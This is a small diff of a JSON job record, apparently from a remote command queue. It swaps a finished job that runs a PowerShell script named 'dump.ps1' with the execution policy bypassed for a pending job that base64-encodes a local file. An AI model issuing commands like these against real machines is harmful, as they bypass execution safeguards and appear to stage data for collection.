@@ -1,7 +1,6 @@
 {
-  "id": "dbea946c1d29",
-  "cmd": "python C:\\Temp\\pc1.py sh 'powershell -NoProfile -ExecutionPolicy Bypass -File C:\\Temp\\dump.ps1'",
-  "state": "done",
-  "created": "2026-12-09T13:30:29Z",
-  "doneAt": "2026-12-09T13:30:40Z"
+  "id": "53096c5adcee",
+  "cmd": "$b64=[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\\AX-Runtime\\axuia.txt')); $b64.Length",
+  "state": "pending",
+  "created": "2026-12-09T13:30:46Z"
 }
